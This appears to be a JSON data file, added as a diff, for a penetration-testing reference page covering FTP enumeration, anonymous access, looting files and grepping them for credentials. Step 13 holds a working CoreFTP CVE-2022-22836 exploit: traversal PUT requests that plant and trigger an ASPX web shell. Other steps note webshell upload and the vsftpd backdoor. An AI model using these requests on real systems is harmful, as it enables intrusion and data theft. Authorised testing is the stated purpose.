@@ -1,0 +1,733 @@
+{
+ "id": "4011e51238b581df8e65eb2517720af2",
+ "slug": "ftp",
+ "title": "FTP — Complete Command Reference",
+ "navTitle": "",
+ "icon": "📂",
+ "sector": "network",
+ "group": "network",
+ "groupLabel": "Network Services",
+ "kind": "service",
+ "order": 10,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "ftp"
+ ],
+ "description": "confirm FTP, test anonymous access, pull everything readable, and know exactly what to check next — without confusing FTP, FTPS and SFTP.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "ftp-priority-status-legend",
+   "title": "Priority & status legend",
+   "rawTitle": "Priority & status legend",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "**Priority:** Core / Conditional / Advanced. **Status:** **Lab Tested** = executed against an authorised lab target · **Simulated** = exercised with simulated output or fixtures · **Syntax Checked** = flags checked against the installed tool here · **Environment Dependent** = needs a specific tool, version or host configuration · **Documented** = standard technique, not run here."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-prerequisites-and-execution-location",
+   "title": "Prerequisites and execution location",
+   "rawTitle": "Prerequisites and execution location",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "**Runs on:** Kali Linux.",
+      "**Needs:** `ftp` or `lftp`; `wget`/`curl`; `nmap`.",
+      "**Protocol distinction — do not mix these up:**",
+      "**FTP** — port 21 control, plaintext, separate data connection (active/passive).",
+      "**FTPS** — FTP over TLS; still port 21 with `AUTH TLS`, or implicit on 990.",
+      "**SFTP** — SSH subsystem on port 22. It is **not** FTP and none of the FTP commands below apply. Use SSH — Complete Command Reference."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-pivoting-variant-internal-hosts-only",
+   "title": "Pivoting variant — internal hosts only",
+   "rawTitle": "Pivoting variant — internal hosts only",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "`proxychains4 ftp -p <TARGET_IP>` carries the control channel, but FTP needs a **second** data connection, which SOCKS handles badly. Prefer an explicit forward: `ssh -L 2121:<TARGET_IP>:21 <USERNAME>@<PIVOT_HOST>`, then `ftp -p 127.0.0.1 2121` (passive). If active mode is required, the forward must be reversed — `ssh -R` — because the target connects back to you."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-detect-ftp",
+   "title": "Detect FTP",
+   "rawTitle": "1. Detect FTP",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ftp-01",
+     "n": "01",
+     "title": "Confirm the service and version",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -sCV -p21 <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`21/tcp open ftp` plus product/version, and whether `ftp-syst`/`ftp-anon` ran as part of `-sC`.",
+      "decision": "open → Step 02. Version like `vsftpd 3.0.3` is common and **not** automatically vulnerable.",
+      "next": "Step 02.",
+      "mistake": "assuming the banner version is exploitable — check the distribution's patches first.",
+      "evidence": "the banner and version."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ftp-02",
+     "n": "02",
+     "title": "FTP NSE checks",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -p21 --script ftp-anon,ftp-syst,ftp-vsftpd-backdoor <TARGET_IP>"
+      },
+      {
+       "lang": "bash",
+       "code": "# manual anonymous check — 230 = granted, 530 = denied, no 230/530 line = read the full trace\ncurl -sS --max-time 10 -v ftp://anonymous:anonymous@<TARGET_IP>/ 2>&1 | grep -E '^< (220|230|530)'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`Anonymous FTP login allowed`, `ftp-syst` server type/features, backdoor response.",
+      "failure": "no `ftp-anon` line at all **does not prove** anonymous is off. The script prints nothing on some servers and builds — during this site's audit a local pyftpdlib server granted anonymous login while `ftp-anon` returned nothing. Treat an empty result as **inconclusive**, run the manual check above, and only then decide.",
+      "decision": "read the result three ways (table above). `Anonymous FTP login allowed` → Step 03, then log in at Step 04. Backdoor positive → Step 09 (validate first; most 2.3.4 builds are clean). Neither line printed → manual check, then Step 03/04 or Step 06.",
+      "next": "Step 03 when anonymous works, Step 06 when it is denied.",
+      "mistake": "`ftp-bounce` is obsolete on modern servers, and an empty script result is not a negative — confirm it by hand before you write the service off.",
+      "evidence": "the anonymous result and the manual check that confirmed it — it is usually the whole path."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [
+      {
+       "type": "table",
+       "headers": [
+        "Result",
+        "What it means",
+        "Next action"
+       ],
+       "rows": [
+        [
+         "`Anonymous FTP login allowed`",
+         "Anonymous access confirmed",
+         "Step 03 for the banner, then Step 04 to list files"
+        ],
+        [
+         "`Anonymous FTP login denied`, or the manual check prints `530`",
+         "Anonymous access is really refused",
+         "Stop anonymous attempts — go to Step 06 with credentials"
+        ],
+        [
+         "No `ftp-anon` line, and the manual check prints no `230`/`530`",
+         "Inconclusive: the scanner gave you nothing either way",
+         "Investigate the trace (timeout, TLS-only, proxy); only a refused login closes this path"
+        ]
+       ]
+      }
+     ],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-enumerate-the-daemon",
+   "title": "Enumerate the daemon",
+   "rawTitle": "2. Enumerate the daemon",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ftp-03",
+     "n": "03",
+     "title": "Read the banner directly",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nc -nv <TARGET_IP> 21"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`220 (vsFTPd 3.0.3)` or similar; sometimes a hostname or internal domain.",
+      "decision": "banner reveals a hostname → add it to `/etc/hosts` and check DNS/vhosts.",
+      "next": "Step 04.",
+      "mistake": "leaving the connection open — type `QUIT` or Ctrl-C.",
+      "evidence": "the banner line, especially any hostname."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-anonymous-access",
+   "title": "Anonymous access",
+   "rawTitle": "3. Anonymous access",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ftp-04",
+     "n": "04",
+     "title": "Try the anonymous account",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ftp -p <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`230 Login successful` (or `230 Anonymous access granted`).",
+      "decision": "success → Step 06. `530` → anonymous disabled, move on unless you have credentials.",
+      "next": "Step 06.",
+      "mistake": "`-p` means **passive mode**, not \"port\". The login is `anonymous` with any password (conventionally an email).",
+      "evidence": "the login response and directory listing."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ftp-05",
+     "n": "05",
+     "title": "Anonymous access with lftp",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Environment Dependent",
+     "statusRaw": "Environment Dependent",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "lftp -u anonymous,anonymous <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "`lftp` is an optional extra (`sudo apt install lftp`) and is **not** installed on the build host used for this audit — that is why this step is **Environment Dependent**. Step 04 (`ftp`) and Step 07 (`wget`) do the same job with tools that ship by default.",
+      "lookFor": "`lftp:~>` prompt.",
+      "decision": "works → `ls`, then `mirror` (Step 07). Fails or the command is missing → fall back to `ftp` or `wget`.",
+      "next": "Step 07.",
+      "mistake": "lftp is not always installed (`sudo apt install lftp`); it is optional.",
+      "evidence": "same as Step 04."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-log-in-and-list",
+   "title": "Log in and list",
+   "rawTitle": "4. Log in and list",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ftp-06",
+     "n": "06",
+     "title": "List and navigate",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ftp -p <TARGET_IP>\n# at the ftp> prompt\nls -la\nbinary"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "directories named `backup`, `public`, `upload`, `www`, `conf`; dotfiles; `*.zip`, `*.sql`, `*.bak`.",
+      "decision": "`www` or `public_html` present → the FTP root may be web-served: check HTTP & HTTPS — Complete Command Reference on 80/443.",
+      "next": "Step 07.",
+      "mistake": "forgetting `binary` before downloading archives — ASCII mode corrupts zips and binaries.",
+      "evidence": "the recursive listing."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-download-and-mirror",
+   "title": "Download and mirror",
+   "rawTitle": "5. Download and mirror",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ftp-07",
+     "n": "07",
+     "title": "Mirror everything",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "mkdir -p <OUTPUT_DIR> && cd <OUTPUT_DIR>\nwget -m ftp://anonymous:anonymous@<TARGET_IP>/"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a mirrored tree and a transfer log ending without errors.",
+      "decision": "passive mode fails (`425`) → add `--no-passive-ftp` (forces active; only if your host is reachable from the target). Credentials → `ftp://<USERNAME>:<PASSWORD>@<TARGET_IP>/`.",
+      "next": "Step 09.",
+      "mistake": "credentials in the URL end up in shell history and process listings — acceptable in a lab, not in real engagements.",
+      "evidence": "the mirrored files with timestamps."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "ftp-08",
+     "n": "08",
+     "title": "Single file over an interactive session",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ftp -p <TARGET_IP>\n# at the ftp> prompt\nbinary\nget <FILE> <OUTPUT_FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`226 Transfer complete`.",
+      "decision": "`550 Failed to open file` → wrong path or no read permission.",
+      "next": "Step 09.",
+      "mistake": "`get file` without an output path writes to the current directory and can overwrite evidence.",
+      "evidence": "the file and the exact command."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-inspect-what-you-pulled",
+   "title": "Inspect what you pulled",
+   "rawTitle": "6. Inspect what you pulled",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ftp-09",
+     "n": "09",
+     "title": "Triage the contents",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "find . -type f -exec file {} +\ngrep -RIn -E 'pass|pwd|secret|token|key|user' ."
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "config files, SQL dumps, SSH keys, scripts with credentials, `.bash_history`, `*.bak`.",
+      "decision": "credentials → validate elsewhere (SSH/SMB/HTTP). Source code → look for upload endpoints and hardcoded paths.",
+      "next": "Step 10, or the service the credentials belong to.",
+      "mistake": "only reading filenames — the interesting data is usually inside <code>.conf, <code>.env, `*.sql`, `*.php`.",
+      "evidence": "file path plus the line containing the finding."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-version-and-configuration-investigation",
+   "title": "Version and configuration investigation",
+   "rawTitle": "7. Version and configuration investigation",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ftp-10",
+     "n": "10",
+     "title": "Check the version against known issues",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "searchsploit vsftpd 3.0.3\nsearchsploit proftpd"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "matching exploits and their required conditions.",
+      "decision": "candidate found → read it fully and confirm the exact build before running anything.",
+      "next": "Step 11 only with authorisation.",
+      "mistake": "the vsftpd 2.3.4 backdoor (CVE-2011-2523) only affects the specific trojanised source release — most distributions shipped a clean 2.3.4.",
+      "evidence": "the version string plus the exploit's prerequisites."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-write-access-conditional",
+   "title": "Write access (conditional)",
+   "rawTitle": "8. Write access (conditional)",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ftp-11",
+     "n": "11",
+     "title": "Test write permission with a harmless file",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "echo test > /tmp/test.txt\nftp -p <TARGET_IP>\n# at the ftp> prompt\nput /tmp/test.txt"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`226 Transfer complete`, or `550 Permission denied`.",
+      "decision": "writable **and** the directory maps to a web root → an upload path may exist; confirm the web path before uploading anything else. Writable but not web-served → limited value.",
+      "next": "HTTP & HTTPS — Complete Command Reference if web-served.",
+      "mistake": "overwriting or deleting existing files. Upload a new, uniquely named file and remove it afterwards.",
+      "evidence": "the upload confirmation and the resulting URL/path."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-authorised-exploitation-paths",
+   "title": "Authorised exploitation paths",
+   "rawTitle": "9. Authorised exploitation paths",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ftp-12",
+     "n": "12",
+     "title": "Prerequisites before attempting anything",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [],
+     "outputs": [],
+     "fields": {
+      "lookFor": "",
+      "decision": "",
+      "next": "",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "- **Backdoored vsftpd 2.3.4** — only the trojanised release; trigger opens a shell on 6200. Confirm the build first; this is not a generic 2.3.4 exploit.\n- **Anonymous write + web root** — upload a webshell only if the FTP directory is served by HTTP and the extension is executable.\n- **Weak credentials** — after reading any policy; FTP has no lockout by default, but brute force is slow and noisy.\n- **ProFTPD ****`mod_copy`** — `SITE CPFR`/`SITE CPTO` can copy files without auth on misconfigured servers (version-dependent).\n> Every item above is a lab technique. None of them is a first step, and each needs its precondition verified first.",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-known-vulnerability-spot-check-coreftp-cve-2022-22836",
+   "title": "Known-vulnerability spot check: CoreFTP (CVE-2022-22836)",
+   "rawTitle": "10. Known-vulnerability spot check: CoreFTP (CVE-2022-22836)",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "ftp-13",
+     "n": "13",
+     "title": "CoreFTP HTTPS PUT traversal",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -k -I https://<TARGET_IP>/\ncurl -k -s -u <USERNAME>:<PASSWORD> https://<TARGET_IP>/ | head"
+      },
+      {
+       "lang": "bash",
+       "code": "# proof of write: escape the sandbox before the path is normalised\ncurl -k -X PUT -H \"Host: <TARGET_IP>\" --basic -u <USERNAME>:<PASSWORD> \\\n  --data-binary \"poc\" --path-as-is \"https://<TARGET_IP>/../../../../../../whoops\""
+      },
+      {
+       "lang": "bash",
+       "code": "# place an ASPX shell in the IIS root, then trigger it\ncurl -k -X PUT -H \"Host: <TARGET_IP>\" --basic -u <USERNAME>:<PASSWORD> \\\n  --data-binary \"@<FILE>\" --path-as-is \"https://<TARGET_IP>/../../../../../../inetpub/wwwroot/shell.aspx\"\ncurl -s \"http://<TARGET_IP>/shell.aspx?cmd=whoami\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "Core FTP Server below build 727 with its HTTPS interface enabled and a working account — the flaw is in the HTTPS side, not the FTP protocol, and it is a path-traversal arbitrary file write.",
+      "lookFor": "a `Server: Core FTP` banner below build 727, the traversal proof file landing outside the sandbox, and command output from the uploaded shell.",
+      "decision": "build below 727 and the PUT succeeds → confirm the file on the target, then drop a shell ([payloads page](#/p/shell-payloads)). Build 727 or later, or the PUT is rejected → not vulnerable; stop and stay with the version checks in Steps 10-12.",
+      "next": "Payloads & Web Shells for the shell, then file-transfer and cleanup.",
+      "mistake": "letting the client normalise `../`. Plain `curl` without `--path-as-is` (and every browser) collapses the traversal before it leaves the box.",
+      "evidence": "the version/build banner, the exact PUT request, the created file path, and the `whoami` output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ftp",
+     "tags": [
+      "ftp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "11. Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`530 Login incorrect`",
+       "Bad credentials, or anonymous disabled",
+       "Try `anonymous`/any password; verify the username"
+      ],
+      [
+       "`530 Permission denied` after login",
+       "Account lacks FTP rights",
+       "Try another account"
+      ],
+      [
+       "`425 Failed to establish connection`",
+       "Passive data port blocked",
+       "`passive` / `-p` on, or `--no-passive-ftp` in wget as a last resort"
+      ],
+      [
+       "Connection hangs after `230`",
+       "Data channel blocked",
+       "Switch passive/active mode"
+      ],
+      [
+       "`550 Failed to open file`",
+       "Path or permission",
+       "`ls` the exact directory first"
+      ],
+      [
+       "`AUTH TLS` refused",
+       "Plain FTP only",
+       "Use `ftp`, not FTPS"
+      ],
+      [
+       "`SSL_connect: wrong version`",
+       "FTPS server with a legacy TLS version",
+       "`openssl s_client -connect <TARGET_IP>:21 -starttls ftp` to inspect"
+      ]
+     ]
+    },
+    {
+     "type": "p",
+     "text": "**Stop condition:** anonymous denied, no credentials, and no writable or web-served directory → FTP is a dead end. Move to the next service."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-quick-workflow",
+   "title": "Quick workflow",
+   "rawTitle": "12. Quick workflow",
+   "blocks": [
+    {
+     "type": "ol",
+     "items": [
+      "`nmap -sCV -p21` — version.",
+      "`nmap --script ftp-anon,ftp-syst,ftp-vsftpd-backdoor -p21` — anonymous check.",
+      "`ftp -p <TARGET_IP>` — log in as `anonymous`, `ls -la`.",
+      "`wget -m ftp://anonymous:anonymous@<TARGET_IP>/` — mirror.",
+      "`file` + `grep` the loot — credentials, configs, source.",
+      "`searchsploit"
+     ]
+    },
+    {
+     "type": "p",
+     "text": "` — only if the version is unusual."
+    },
+    {
+     "type": "ol",
+     "items": [
+      "Write test — only if authorised and the directory looks web-served.",
+      "Record the banner, the anonymous result, and every file path you used."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-evidence-to-preserve",
+   "title": "Evidence to preserve",
+   "rawTitle": "13. Evidence to preserve",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The `220` banner and the `230` anonymous response.",
+      "The recursive directory listing.",
+      "Every downloaded file, kept in `<OUTPUT_DIR>` with its original name.",
+      "The exact `get`/`wget` command for anything you quote in the report."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-references",
+   "title": "References",
+   "rawTitle": "15. References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`ftp(1)` — `-p` is passive mode: [https://man7.org/linux/man-pages/man1/ftp.1.html](https://man7.org/linux/man-pages/man1/ftp.1.html)",
+      "NSE `ftp-anon`: [https://nmap.org/nsedoc/scripts/ftp-anon.html](https://nmap.org/nsedoc/scripts/ftp-anon.html)",
+      "vsftpd security notes: [https://security.appspot.com/vsftpd.html](https://security.appspot.com/vsftpd.html)"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "ftp-verification-note",
+   "title": "Verification note",
+   "rawTitle": "16. Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Flags were checked against the local `ftp`, `wget` and `nmap` help output. No FTP session was opened against a live host for this page; everything is **Syntax Checked** or **Documented**. The `ftp -p` clarification (passive mode, not port) is a correction of a common misreading, not a lab result."
+    },
+    {
+     "type": "p",
+     "text": "Step 13 was adapted from the private lotus-vault field notes and checked against the local `curl` help output. CVE-2022-22836 is environment specific: it needs Core FTP Server below build 727 with the HTTPS service enabled, and no such server was available here, so the step is **Documented**. The `--path-as-is` flag is the whole point — without it the client normalises the traversal."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 13,
+ "commandCount": 15
+}
